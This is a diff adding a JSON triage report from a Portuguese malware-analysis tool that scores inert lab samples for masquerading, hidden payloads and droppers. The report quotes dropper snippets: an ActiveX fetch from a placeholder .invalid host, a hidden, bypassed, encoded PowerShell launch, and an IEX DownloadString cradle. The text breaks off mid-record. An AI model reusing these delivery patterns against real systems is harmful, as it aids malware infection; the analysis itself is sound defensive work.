@@ -1,0 +1,1716 @@
+{
+  "ferramenta": "desmonta",
+  "versao": "1.0.0",
+  "gerado_em": "2026-12-14T13:58:53.574147+00:00",
+  "resultados": [
+    {
+      "caminho": "samples/geradas/01_nota_fiscal.txt",
+      "tamanho": 66,
+      "hashes": {
+        "md5": "9be883e8d47241784984dfea164bb5b5",
+        "sha1": "75c6767e641580b419674ece0a093f25756297f0",
+        "sha256": "50ff5c89f93f073204c51272d34adc622711dacf2d14cfc1e1a39dd066f6b7a3"
+      },
+      "tipo_real": "texto",
+      "descricao_tipo": "Arquivo de texto",
+      "extensao": ".txt",
+      "entropia": 4.642,
+      "achados": [],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "normal",
+        "script": {
+          "linhas": 2,
+          "maior_linha": 41
+        },
+        "perfil_entropia": [
+          4.64
+        ]
+      },
+      "filhos": [],
+      "profundidade": 0,
+      "pontuacao": 0,
+      "pontuacao_propria": 0,
+      "veredito": "SEM INDÍCIOS"
+    },
+    {
+      "caminho": "samples/geradas/02_fatura.pdf.exe",
+      "tamanho": 108032,
+      "hashes": {
+        "md5": "19d621a4b2d26d8fa8002548a1b04a32",
+        "sha1": "0d0c5e3b06f56ad12a77da46ab3fdab81acda628",
+        "sha256": "81a618f21cb87db9076134e70388b6e9cb7c2106739011b6a51772d22cae06b7"
+      },
+      "tipo_real": "pe",
+      "descricao_tipo": "Executável Windows (PE/MZ)",
+      "extensao": ".exe",
+      "entropia": 6.087,
+      "achados": [
+        {
+          "categoria": "identidade",
+          "titulo": "Dupla extensão: parece '.pdf', mas é '.exe'",
+          "peso": 35,
+          "detalhe": "02_fatura.pdf.exe",
+          "mitre": "T1036.007"
+        },
+        {
+          "categoria": "pe",
+          "titulo": "Executável SEM assinatura digital",
+          "peso": 8,
+          "detalhe": "",
+          "mitre": "T1553.002"
+        },
+        {
+          "categoria": "pe-api",
+          "titulo": "APIs de anti-debug",
+          "peso": 1,
+          "detalhe": "IsDebuggerPresent",
+          "mitre": "T1622"
+        },
+        {
+          "categoria": "pe-api",
+          "titulo": "APIs de checagem de tempo (anti-sandbox)",
+          "peso": 1,
+          "detalhe": "GetTickCount",
+          "mitre": "T1497.003"
+        },
+        {
+          "categoria": "pe-api",
+          "titulo": "APIs de execução de comandos",
+          "peso": 2,
+          "detalhe": "CreateProcessW",
+          "mitre": "T1106"
+        },
+        {
+          "categoria": "pe-api",
+          "titulo": "APIs de resolução dinâmica de APIs",
+          "peso": 3,
+          "detalhe": "GetProcAddress, LoadLibraryW",
+          "mitre": "T1027.007"
+        },
+        {
+          "categoria": "pe",
+          "titulo": "Nome original declarado é 't64.exe' (arquivo foi renomeado)",
+          "peso": 3,
+          "detalhe": "",
+          "mitre": ""
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "normal",
+        "pe": {
+          "arquitetura": "x64 (64 bits)",
+          "dll": false,
+          "subsistema": "console",
+          "entry_point": "0x427c",
+          "image_base": "0x140000000",
+          "compilado_em": "2022-08-06T06:41:05+00:00",
+          "dotnet": false,
+          "assinado": false,
+          "secoes": [
+            {
+              "nome": ".text",
+              "virtual_size": 60961,
+              "raw_size": 61440,
+              "entropia": 6.39,
+              "permissoes": "R-X"
+            },
+            {
+              "nome": ".rdata",
+              "virtual_size": 14404,
+              "raw_size": 14848,
+              "entropia": 4.84,
+              "permissoes": "R--"
+            },
+            {
+              "nome": ".data",
+              "virtual_size": 16708,
+              "raw_size": 5120,
+              "entropia": 1.98,
+              "permissoes": "RW-"
+            },
+            {
+              "nome": ".pdata",
+              "virtual_size": 2880,
+              "raw_size": 3072,
+              "entropia": 4.62,
+              "permissoes": "R--"
+            },
+            {
+              "nome": ".rsrc",
+              "virtual_size": 21492,
+              "raw_size": 21504,
+              "entropia": 5.48,
+              "permissoes": "R--"
+            },
+            {
+              "nome": ".reloc",
+              "virtual_size": 852,
+              "raw_size": 1024,
+              "entropia": 2.55,
+              "permissoes": "R--"
+            }
+          ],
+          "secao_entry_point": ".text",
+          "dlls_importadas": [
+            "kernel32.dll",
+            "shlwapi.dll"
+          ],
+          "total_imports": 86,
+          "imphash": "c51d659b4b1142d4af3795d09f1d63f7",
+          "apis_suspeitas": {
+            "anti-debug": [
+              "IsDebuggerPresent"
+            ],
+            "resolução dinâmica de APIs": [
+              "GetProcAddress",
+              "LoadLibraryW"
+            ],
+            "execução de comandos": [
+              "CreateProcessW"
+            ],
+            "checagem de tempo (anti-sandbox)": [
+              "GetTickCount"
+            ]
+          },
+          "recursos": [
+            {
+              "tipo": "RT_ICON",
+              "tamanho": 744,
+              "entropia": 4.41
+            },
+            {
+              "tipo": "RT_ICON",
+              "tamanho": 296,
+              "entropia": 4.4
+            },
+            {
+              "tipo": "RT_ICON",
+              "tamanho": 2216,
+              "entropia": 5.26
+            },
+            {
+              "tipo": "RT_ICON",
+              "tamanho": 1384,
+              "entropia": 4.91
+            },
+            {
+              "tipo": "RT_ICON",
+              "tamanho": 9640,
+              "entropia": 5.22
+            },
+            {
+              "tipo": "RT_ICON",
+              "tamanho": 4264,
+              "entropia": 5.14
+            },
+            {
+              "tipo": "RT_ICON",
+              "tamanho": 1128,
+              "entropia": 5.32
+            },
+            {
+              "tipo": "RT_GROUP_ICON",
+              "tamanho": 104,
+              "entropia": 2.79
+            },
+            {
+              "tipo": "RT_VERSION",
+              "tamanho": 776,
+              "entropia": 3.39
+            },
+            {
+              "tipo": "RT_MANIFEST",
+              "tamanho": 346,
+              "entropia": 4.8
+            }
+          ],
+          "versao": {
+            "CompanyName": "Simple Launcher User",
+            "FileDescription": "Simple Launcher Executable",
+            "FileVersion": "1.1.0.14",
+            "InternalName": "t64.exe",
+            "LegalCopyright": "Copyright (C) Simple Launcher User",
+            "OriginalFilename": "t64.exe",
+            "ProductName": "Simple Launcher",
+            "ProductVersion": "1.1.0.14"
+          }
+        },
+        "total_strings": 599
+      },
+      "filhos": [],
+      "profundidade": 0,
+      "pontuacao": 53,
+      "pontuacao_propria": 53,
+      "veredito": "SUSPEITO"
+    },
+    {
+      "caminho": "samples/geradas/03_boleto.pdf",
+      "tamanho": 391,
+      "hashes": {
+        "md5": "65a5c37ac94b42fb63cb12c12027dc0e",
+        "sha1": "04606017c63bc376c69c5fa028636e2f4a0aeeb7",
+        "sha256": "163d7b113fbafa063c2d3862b7bfe1842f1a2c44313ee8d2c2983f2cb98f87ce"
+      },
+      "tipo_real": "pdf",
+      "descricao_tipo": "Documento PDF",
+      "extensao": ".pdf",
+      "entropia": 5.068,
+      "achados": [
+        {
+          "categoria": "documento",
+          "titulo": "Nomes de objetos PDF ofuscados com #hex (ex.: /J#61vaScript)",
+          "peso": 20,
+          "detalhe": "",
+          "mitre": "T1027"
+        },
+        {
+          "categoria": "documento",
+          "titulo": "PDF contém JavaScript",
+          "peso": 20,
+          "detalhe": "1 ocorrência(s)",
+          "mitre": "T1059.007"
+        },
+        {
+          "categoria": "documento",
+          "titulo": "PDF contém código JS",
+          "peso": 10,
+          "detalhe": "1 ocorrência(s)",
+          "mitre": "T1059.007"
+        },
+        {
+          "categoria": "documento",
+          "titulo": "PDF executa uma ação ao abrir (/OpenAction)",
+          "peso": 10,
+          "detalhe": "1 ocorrência(s)",
+          "mitre": "T1204.002"
+        },
+        {
+          "categoria": "documento",
+          "titulo": "Combinação JavaScript + OpenAction: código roda assim que o PDF abre",
+          "peso": 15,
+          "detalhe": "",
+          "mitre": "T1204.002"
+        },
+        {
+          "categoria": "yara",
+          "titulo": "Regra YARA: PDF_Conteudo_Ativo",
+          "peso": 25,
+          "detalhe": "PDF com JavaScript/Launch disparado na abertura [$js2@0xfc, $o1@0x36]",
+          "mitre": "T1204.002"
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "normal",
+        "pdf_palavras_chave": {
+          "/JavaScript": 1,
+          "/JS": 1,
+          "/OpenAction": 1,
+          "/AA": 0,
+          "/Launch": 0,
+          "/EmbeddedFile": 0,
+          "/RichMedia": 0,
+          "/XFA": 0,
+          "/SubmitForm": 0,
+          "/URI": 0,
+          "/ObjStm": 0
+        },
+        "pdf_js_trechos": [
+          "app.alert\\('Amostra inerte do Desmonta'\\"
+        ],
+        "pdf_streams": 0,
+        "total_strings": 9,
+        "perfil_entropia": [
+          5.07
+        ]
+      },
+      "filhos": [],
+      "profundidade": 0,
+      "pontuacao": 100,
+      "pontuacao_propria": 100,
+      "veredito": "ALTO RISCO"
+    },
+    {
+      "caminho": "samples/geradas/04_pedido.zip",
+      "tamanho": 659,
+      "hashes": {
+        "md5": "ab147cdfcf71e618ff92103171dfad1a",
+        "sha1": "6e6ebe5cbc953541b9e2871f237a2430ff1c3943",
+        "sha256": "11745ca7b5d74d71b8554c77a72577695497e11350da3a32805f13986604c518"
+      },
+      "tipo_real": "zip",
+      "descricao_tipo": "Arquivo ZIP",
+      "extensao": ".zip",
+      "entropia": 7.385,
+      "achados": [
+        {
+          "categoria": "conteiner",
+          "titulo": "Contêiner entrega 1 arquivo(s) executável(is)/script(s)",
+          "peso": 10,
+          "detalhe": "nota_fiscal_2026.js",
+          "mitre": "T1204.002"
+        },
+        {
+          "categoria": "conteiner",
+          "titulo": "Poucos arquivos e um deles executável: padrão de entrega de malware",
+          "peso": 10,
+          "detalhe": "",
+          "mitre": "T1566.001"
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "muito alta (comprimido/cifrado)",
+        "total_strings": 3,
+        "conteiner_itens": 1
+      },
+      "filhos": [
+        {
+          "caminho": "samples/geradas/04_pedido.zip!/nota_fiscal_2026.js",
+          "tamanho": 743,
+          "hashes": {
+            "md5": "0c9f1ab80b624421cb0a2d4973523551",
+            "sha1": "c9bacae100acd26053df1c3f3d242f559e1710b1",
+            "sha256": "50148c5db599e396065ec9691bd800ac05abdfd4fe10995da9ae33150f07cdbe"
+          },
+          "tipo_real": "script",
+          "descricao_tipo": "Script/texto (.js)",
+          "extensao": ".js",
+          "entropia": 5.51,
+          "achados": [
+            {
+              "categoria": "identidade",
+              "titulo": "Extensão '.js' é executada diretamente pelo Windows",
+              "peso": 5,
+              "detalhe": "",
+              "mitre": ""
+            },
+            {
+              "categoria": "script",
+              "titulo": "PowerShell com comando codificado (-enc)",
+              "peso": 25,
+              "detalhe": "oleto.ps1\", false);   sh.Run(\"powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQ",
+              "mitre": "T1059.001"
+            },
+            {
+              "categoria": "script",
+              "titulo": "PowerShell com janela oculta",
+              "peso": 15,
+              "detalhe": "e);   sh.Run(\"powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC",
+              "mitre": "T1564.003"
+            },
+            {
+              "categoria": "script",
+              "titulo": "Bypass da política de execução do PowerShell",
+              "peso": 15,
+              "detalhe": "un(\"powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0",
+              "mitre": "T1059.001"
+            },
+            {
+              "categoria": "script",
+              "titulo": "Objeto COM de execução de comandos",
+              "peso": 15,
+              "detalhe": "var sh = new ActiveXObject(\"WScript.Shell\");   var x = new ActiveXObject(\"MSXML2.XMLHTTP\");",
+              "mitre": "T1059.005"
+            },
+            {
+              "categoria": "script",
+              "titulo": "Criação de objeto ActiveX/COM",
+              "peso": 8,
+              "detalhe": "nota fiscal\"):   var sh = new ActiveXObject(\"WScript.Shell\");   var x = new ActiveXObject(\"MS",
+              "mitre": "T1059"
+            },
+            {
+              "categoria": "script",
+              "titulo": "3 camada(s) de ofuscação revertida(s) estaticamente",
+              "peso": 10,
+              "detalhe": "PowerShell -EncodedCommand (Base64 + UTF-16LE), String.fromCharCode, Concatenação de strings desfeita",
+              "mitre": "T1140"
+            },
+            {
+              "categoria": "yara",
+              "titulo": "Regra YARA: PowerShell_EncodedCommand",
+              "peso": 25,
+              "detalhe": "PowerShell com -EncodedCommand e janela oculta [$ps@0x16e, $enc@0x192, $hid@0x17e]",
+              "mitre": "T1027"
+            },
+            {
+              "categoria": "yara",
+              "titulo": "Regra YARA: JS_VBS_Dropper_Pattern",
+              "peso": 25,
+              "detalhe": "Script WSH que cria shell e grava/roda arquivos [$a1@0xdd, $a2@0xce, $b1@0x168]",
+              "mitre": "T1059.007"
+            }
+          ],
+          "iocs": {
+            "urls": [
+              "http://cdn-notas.exemplo.invalid/boleto.ps1"
+            ]
+          },
+          "detalhes": {
+            "entropia_classe": "normal",
+            "script": {
+              "linhas": 11,
+              "maior_linha": 195
+            },
+            "desofuscado": [
+              {
+                "tecnica": "PowerShell -EncodedCommand (Base64 + UTF-16LE)",
+                "conteudo": "Write-Host 'Amostra inerte do laboratorio Desmonta'"
+              },
+              {
+                "tecnica": "String.fromCharCode",
+                "conteudo": "powershell"
+              },
+              {
+                "tecnica": "Concatenação de strings desfeita",
+                "conteudo": "// AMOSTRA INERTE DO LABORATÓRIO DESMONTA — a única instrução real é o Echo no final.\n/*\n  Imitação didática de um dropper JavaScript (padrão visto em campanhas de \"nota fiscal\"):\n  var sh = new ActiveXObject(\"WScript.Shell\");\n  var x = new ActiveXObject(\"MSXML2.XMLHTTP\");\n  x.open(\"GET\", \"http://cdn-notas.exemplo.invalid/boleto.ps1\", false);\n  sh.Run(\"powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQAgAGkAbgBlAHIAdABlACAAZABvACAAbABhAGIAbwByAGEAdABvAHIAaQBvACAARABlAHMAbQBvAG4AdABhACcA \", 0);\n  var k = String.fromCharCode(112,111,119,101,114,115,104,101,108,108);\n  var p = \"Wscript.Shell\";\n*/\nWScript.Echo(\"Amostra de laboratorio do Desmonta - nada foi executado.\");\n"
+              }
+            ],
+            "perfil_entropia": [
+              5.51
+            ]
+          },
+          "filhos": [],
+          "profundidade": 1,
+          "pontuacao": 100,
+          "pontuacao_propria": 100,
+          "veredito": "ALTO RISCO"
+        }
+      ],
+      "profundidade": 0,
+      "pontuacao": 100,
+      "pontuacao_propria": 20,
+      "veredito": "ALTO RISCO"
+    },
+    {
+      "caminho": "samples/geradas/05_contrato.docx",
+      "tamanho": 1919,
+      "hashes": {
+        "md5": "cf0656bd8066099dd06d24a5925b72e0",
+        "sha1": "929e576971b7d5a5e7725b3a41f9c4ebb7898827",
+        "sha256": "7d9e70db507affafed6fbe9e2c4b19de0175c74ed71652cf0d91cf82669d0013"
+      },
+      "tipo_real": "ooxml",
+      "descricao_tipo": "Documento Word (OOXML)",
+      "extensao": ".docx",
+      "entropia": 7.253,
+      "achados": [
+        {
+          "categoria": "documento",
+          "titulo": "Template remoto (template injection): baixa a macro ao abrir",
+          "peso": 35,
+          "detalhe": "http://modelos.exemplo.invalid/contrato.dotm",
+          "mitre": "T1221"
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "muito alta (comprimido/cifrado)",
+        "ooxml_partes": [
+          "[Content_Types].xml",
+          "_rels/.rels",
+          "word/document.xml",
+          "word/_rels/document.xml.rels",
+          "word/settings.xml",
+          "word/_rels/settings.xml.rels"
+        ],
+        "total_strings": 13
+      },
+      "filhos": [],
+      "profundidade": 0,
+      "pontuacao": 35,
+      "pontuacao_propria": 35,
+      "veredito": "SUSPEITO"
+    },
+    {
+      "caminho": "samples/geradas/06_foto_ferias.jpg",
+      "tamanho": 201,
+      "hashes": {
+        "md5": "955a1da9688cff13b12204803fdebceb",
+        "sha1": "93ef403ea21df4bff387e0bc592757626e84f3aa",
+        "sha256": "168120ae6bdacb15893ba4aae6df1aea460d1b18bb5a06323b46fa476a06dad7"
+      },
+      "tipo_real": "texto",
+      "descricao_tipo": "Arquivo de texto",
+      "extensao": ".jpg",
+      "entropia": 5.146,
+      "achados": [
+        {
+          "categoria": "identidade",
+          "titulo": "Arquivo é texto/script, mas finge ser '.jpg'",
+          "peso": 20,
+          "detalhe": "",
+          "mitre": "T1036.008"
+        },
+        {
+          "categoria": "script",
+          "titulo": "Invoke-Expression (executa texto como código)",
+          "peso": 15,
+          "detalhe": "/img.exemplo.invalid/a.ps1' # IEX (New-Object Net.WebClient).DownloadString($u) Wri",
+          "mitre": "T1059.001"
+        },
+        {
+          "categoria": "script",
+          "titulo": "Função de download (download cradle)",
+          "peso": 20,
+          "detalhe": "alid/a.ps1' # IEX (New-Object Net.WebClient).DownloadString($u) Write-Host 'Amostra inerte do",
+          "mitre": "T1105"
+        },
+        {
+          "categoria": "yara",
+          "titulo": "Regra YARA: PowerShell_Download_Cradle",
+          "peso": 30,
+          "detalhe": "PowerShell que baixa e executa conteúdo da internet [$ps@0x18, $d1@0x82, $d4@0x73]",
+          "mitre": "T1059.001"
+        }
+      ],
+      "iocs": {
+        "urls": [
+          "http://img.exemplo.invalid/a.ps1"
+        ]
+      },
+      "detalhes": {
+        "entropia_classe": "normal",
+        "script": {
+          "linhas": 4,
+          "maior_linha": 55
+        },
+        "perfil_entropia": [
+          5.15
+        ]
+      },
+      "filhos": [],
+      "profundidade": 0,
+      "pontuacao": 85,
+      "pontuacao_propria": 85,
+      "veredito": "ALTO RISCO"
+    },
+    {
+      "caminho": "samples/geradas/07_wallpaper.png",
+      "tamanho": 108102,
+      "hashes": {
+        "md5": "5ebdd6e0e119eaf757274163ce6c7ba2",
+        "sha1": "a0f8c4180900b89f200f4dd24e7ddbf03e2cb07e",
+        "sha256": "fbfe828986a66daeca2acbfc32003cc388719d9bf7371a29f042a3ecc9727a5e"
+      },
+      "tipo_real": "png",
+      "descricao_tipo": "Imagem PNG",
+      "extensao": ".png",
+      "entropia": 6.089,
+      "achados": [
+        {
+          "categoria": "oculto",
+          "titulo": "Executável cifrado com XOR de 1 byte (chave 0x5a)",
+          "peso": 50,
+          "detalhe": "stub DOS cifrado no offset 0x94",
+          "mitre": "T1027.013"
+        },
+        {
+          "categoria": "oculto",
+          "titulo": "108032 bytes escondidos depois do fim do PNG",
+          "peso": 15,
+          "detalhe": "início: 1700ca5a595a5a5a5e5a5a5aa5a55a5a | entropia 6.09",
+          "mitre": "T1027.003"
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "normal",
+        "total_strings": 1814,
+        "xor_chave": "0x5a",
+        "xor_offset": 70,
+        "dados_anexados_offset": 70
+      },
+      "filhos": [
+        {
+          "caminho": "samples/geradas/07_wallpaper.png!/[xor-0x5a@0x46].bin",
+          "tamanho": 108032,
+          "hashes": {
+            "md5": "19d621a4b2d26d8fa8002548a1b04a32",
+            "sha1": "0d0c5e3b06f56ad12a77da46ab3fdab81acda628",
+            "sha256": "81a618f21cb87db9076134e70388b6e9cb7c2106739011b6a51772d22cae06b7"
+          },
+          "tipo_real": "pe",
+          "descricao_tipo": "Executável Windows (PE/MZ)",
+          "extensao": ".bin",
+          "entropia": 6.087,
+          "achados": [
+            {
+              "categoria": "pe",
+              "titulo": "Executável SEM assinatura digital",
+              "peso": 8,
+              "detalhe": "",
+              "mitre": "T1553.002"
+            },
+            {
+              "categoria": "pe-api",
+              "titulo": "APIs de anti-debug",
+              "peso": 1,
+              "detalhe": "IsDebuggerPresent",
+              "mitre": "T1622"
+            },
+            {
+              "categoria": "pe-api",
+              "titulo": "APIs de checagem de tempo (anti-sandbox)",
+              "peso": 1,
+              "detalhe": "GetTickCount",
+              "mitre": "T1497.003"
+            },
+            {
+              "categoria": "pe-api",
+              "titulo": "APIs de execução de comandos",
+              "peso": 2,
+              "detalhe": "CreateProcessW",
+              "mitre": "T1106"
+            },
+            {
+              "categoria": "pe-api",
+              "titulo": "APIs de resolução dinâmica de APIs",
+              "peso": 3,
+              "detalhe": "GetProcAddress, LoadLibraryW",
+              "mitre": "T1027.007"
+            },
+            {
+              "categoria": "pe",
+              "titulo": "Nome original declarado é 't64.exe' (arquivo foi renomeado)",
+              "peso": 3,
+              "detalhe": "",
+              "mitre": ""
+            }
+          ],
+          "iocs": {},
+          "detalhes": {
+            "entropia_classe": "normal",
+            "pe": {
+              "arquitetura": "x64 (64 bits)",
+              "dll": false,
+              "subsistema": "console",
+              "entry_point": "0x427c",
+              "image_base": "0x140000000",
+              "compilado_em": "2022-08-06T06:41:05+00:00",
+              "dotnet": false,
+              "assinado": false,
+              "secoes": [
+                {
+                  "nome": ".text",
+                  "virtual_size": 60961,
+                  "raw_size": 61440,
+                  "entropia": 6.39,
+                  "permissoes": "R-X"
+                },
+                {
+                  "nome": ".rdata",
+                  "virtual_size": 14404,
+                  "raw_size": 14848,
+                  "entropia": 4.84,
+                  "permissoes": "R--"
+                },
+                {
+                  "nome": ".data",
+                  "virtual_size": 16708,
+                  "raw_size": 5120,
+                  "entropia": 1.98,
+                  "permissoes": "RW-"
+                },
+                {
+                  "nome": ".pdata",
+                  "virtual_size": 2880,
+                  "raw_size": 3072,
+                  "entropia": 4.62,
+                  "permissoes": "R--"
+                },
+                {
+                  "nome": ".rsrc",
+                  "virtual_size": 21492,
+                  "raw_size": 21504,
+                  "entropia": 5.48,
+                  "permissoes": "R--"
+                },
+                {
+                  "nome": ".reloc",
+                  "virtual_size": 852,
+                  "raw_size": 1024,
+                  "entropia": 2.55,
+                  "permissoes": "R--"
+                }
+              ],
+              "secao_entry_point": ".text",
+              "dlls_importadas": [
+                "kernel32.dll",
+                "shlwapi.dll"
+              ],
+              "total_imports": 86,
+              "imphash": "c51d659b4b1142d4af3795d09f1d63f7",
+              "apis_suspeitas": {
+                "anti-debug": [
+                  "IsDebuggerPresent"
+                ],
+                "resolução dinâmica de APIs": [
+                  "GetProcAddress",
+                  "LoadLibraryW"
+                ],
+                "execução de comandos": [
+                  "CreateProcessW"
+                ],
+                "checagem de tempo (anti-sandbox)": [
+                  "GetTickCount"
+                ]
+              },
+              "recursos": [
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 744,
+                  "entropia": 4.41
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 296,
+                  "entropia": 4.4
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 2216,
+                  "entropia": 5.26
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 1384,
+                  "entropia": 4.91
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 9640,
+                  "entropia": 5.22
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 4264,
+                  "entropia": 5.14
+                },
+                {
+                  "tipo": "RT_ICON",
+                  "tamanho": 1128,
+                  "entropia": 5.32
+                },
+                {
+                  "tipo": "RT_GROUP_ICON",
+                  "tamanho": 104,
+                  "entropia": 2.79
+                },
+                {
+                  "tipo": "RT_VERSION",
+                  "tamanho": 776,
+                  "entropia": 3.39
+                },
+                {
+                  "tipo": "RT_MANIFEST",
+                  "tamanho": 346,
+                  "entropia": 4.8
+                }
+              ],
+              "versao": {
+                "CompanyName": "Simple Launcher User",
+                "FileDescription": "Simple Launcher Executable",
+                "FileVersion": "1.1.0.14",
+                "InternalName": "t64.exe",
+                "LegalCopyright": "Copyright (C) Simple Launcher User",
+                "OriginalFilename": "t64.exe",
+                "ProductName": "Simple Launcher",
+                "ProductVersion": "1.1.0.14"
+              }
+            },
+            "total_strings": 599,
+            "extraido_por": "desmonta (payload escondido)"
+          },
+          "filhos": [],
+          "profundidade": 1,
+          "pontuacao": 18,
+          "pontuacao_propria": 18,
+          "veredito": "BAIXO"
+        }
+      ],
+      "profundidade": 0,
+      "pontuacao": 65,
+      "pontuacao_propria": 65,
+      "veredito": "ALTO RISCO"
+    },
+    {
+      "caminho": "samples/geradas/08_dados.bin",
+      "tamanho": 65536,
+      "hashes": {
+        "md5": "8d0ce0af2d35b1044daa7f09ddc6162c",
+        "sha1": "e3d68382ddff42323b158b8edf1ee6e34cc93cda",
+        "sha256": "96d92acbaa9bb70095b27e669c8e317d8b5d20e0606543776dfb41254cfd52de"
+      },
+      "tipo_real": "desconhecido",
+      "descricao_tipo": "Binário sem assinatura conhecida",
+      "extensao": ".bin",
+      "entropia": 7.997,
+      "achados": [
+        {
+          "categoria": "oculto",
+          "titulo": "Binário sem formato conhecido e totalmente aleatório (payload cifrado?)",
+          "peso": 10,
+          "detalhe": "",
+          "mitre": "T1027"
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "muito alta (comprimido/cifrado)",
+        "total_strings": 268,
+        "perfil_entropia": [
+          7.96,
+          7.95,
+          7.96,
+          7.95,
+          7.95,
+          7.95,
+          7.96,
+          7.95,
+          7.96,
+          7.95,
+          7.96,
+          7.96,
+          7.95,
+          7.95,
+          7.95,
+          7.95
+        ]
+      },
+      "filhos": [],
+      "profundidade": 0,
+      "pontuacao": 10,
+      "pontuacao_propria": 10,
+      "veredito": "BAIXO"
+    },
+    {
+      "caminho": "samples/geradas/09_entrega.zip",
+      "tamanho": 877,
+      "hashes": {
+        "md5": "4de08aae42e429037e8436eed3e0ae03",
+        "sha1": "01f15062a72ca1affc3646c533efb12ee8ee1492",
+        "sha256": "a1ad8195367ae8cce7b04d99cd42b9d4ec14041e788bcd410f7b4e0c06d68eef"
+      },
+      "tipo_real": "zip",
+      "descricao_tipo": "Arquivo ZIP",
+      "extensao": ".zip",
+      "entropia": 7.372,
+      "achados": [
+        {
+          "categoria": "conteiner",
+          "titulo": "Contêiner dentro de contêiner (camadas para driblar filtros)",
+          "peso": 5,
+          "detalhe": "",
+          "mitre": "T1027"
+        }
+      ],
+      "iocs": {},
+      "detalhes": {
+        "entropia_classe": "muito alta (comprimido/cifrado)",
+        "total_strings": 11,
+        "conteiner_itens": 2
+      },
+      "filhos": [
+        {
+          "caminho": "samples/geradas/09_entrega.zip!/LEIA-ME.txt",
+          "tamanho": 24,
+          "hashes": {
+            "md5": "15e301bc92e9d677c011e80855be862a",
+            "sha1": "0399a244c5152fc5bd4a70ed103c2d46c944fb5c",
+            "sha256": "0873a69a51607114d683847bbe3a76819034a6b542ea0cc01e36caafda779436"
+          },
+          "tipo_real": "texto",
+          "descricao_tipo": "Arquivo de texto",
+          "extensao": ".txt",
+          "entropia": 3.486,
+          "achados": [],
+          "iocs": {},
+          "detalhes": {
+            "entropia_classe": "baixa",
+            "script": {
+              "linhas": 1,
+              "maior_linha": 24
+            },
+            "perfil_entropia": [
+              3.49
+            ]
+          },
+          "filhos": [],
+          "profundidade": 1,
+          "pontuacao": 0,
+          "pontuacao_propria": 0,
+          "veredito": "SEM INDÍCIOS"
+        },
+        {
+          "caminho": "samples/geradas/09_entrega.zip!/pedido.zip",
+          "tamanho": 659,
+          "hashes": {
+            "md5": "ab147cdfcf71e618ff92103171dfad1a",
+            "sha1": "6e6ebe5cbc953541b9e2871f237a2430ff1c3943",
+            "sha256": "11745ca7b5d74d71b8554c77a72577695497e11350da3a32805f13986604c518"
+          },
+          "tipo_real": "zip",
+          "descricao_tipo": "Arquivo ZIP",
+          "extensao": ".zip",
+          "entropia": 7.385,
+          "achados": [
+            {
+              "categoria": "conteiner",
+              "titulo": "Contêiner entrega 1 arquivo(s) executável(is)/script(s)",
+              "peso": 10,
+              "detalhe": "nota_fiscal_2026.js",
+              "mitre": "T1204.002"
+            },
+            {
+              "categoria": "conteiner",
+              "titulo": "Poucos arquivos e um deles executável: padrão de entrega de malware",
+              "peso": 10,
+              "detalhe": "",
+              "mitre": "T1566.001"
+            }
+          ],
+          "iocs": {},
+          "detalhes": {
+            "entropia_classe": "muito alta (comprimido/cifrado)",
+            "total_strings": 3,
+            "conteiner_itens": 1
+          },
+          "filhos": [
+            {
+              "caminho": "samples/geradas/09_entrega.zip!/pedido.zip!/nota_fiscal_2026.js",
+              "tamanho": 743,
+              "hashes": {
+                "md5": "0c9f1ab80b624421cb0a2d4973523551",
+                "sha1": "c9bacae100acd26053df1c3f3d242f559e1710b1",
+                "sha256": "50148c5db599e396065ec9691bd800ac05abdfd4fe10995da9ae33150f07cdbe"
+              },
+              "tipo_real": "script",
+              "descricao_tipo": "Script/texto (.js)",
+              "extensao": ".js",
+              "entropia": 5.51,
+              "achados": [
+                {
+                  "categoria": "identidade",
+                  "titulo": "Extensão '.js' é executada diretamente pelo Windows",
+                  "peso": 5,
+                  "detalhe": "",
+                  "mitre": ""
+                },
+                {
+                  "categoria": "script",
+                  "titulo": "PowerShell com comando codificado (-enc)",
+                  "peso": 25,
+                  "detalhe": "oleto.ps1\", false);   sh.Run(\"powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQ",
+                  "mitre": "T1059.001"
+                },
+                {
+                  "categoria": "script",
+                  "titulo": "PowerShell com janela oculta",
+                  "peso": 15,
+                  "detalhe": "e);   sh.Run(\"powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC",
+                  "mitre": "T1564.003"
+                },
+                {
+                  "categoria": "script",
+                  "titulo": "Bypass da política de execução do PowerShell",
+                  "peso": 15,
+                  "detalhe": "un(\"powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0",
+                  "mitre": "T1059.001"
+                },
+                {
+                  "categoria": "script",
+                  "titulo": "Objeto COM de execução de comandos",
+                  "peso": 15,
+                  "detalhe": "var sh = new ActiveXObject(\"WScript.Shell\");   var x = new ActiveXObject(\"MSXML2.XMLHTTP\");",
+                  "mitre": "T1059.005"
+                },
+                {
+                  "categoria": "script",
+                  "titulo": "Criação de objeto ActiveX/COM",
+                  "peso": 8,
+                  "detalhe": "nota fiscal\"):   var sh = new ActiveXObject(\"WScript.Shell\");   var x = new ActiveXObject(\"MS",
+                  "mitre": "T1059"
+                },
+                {
+                  "categoria": "script",
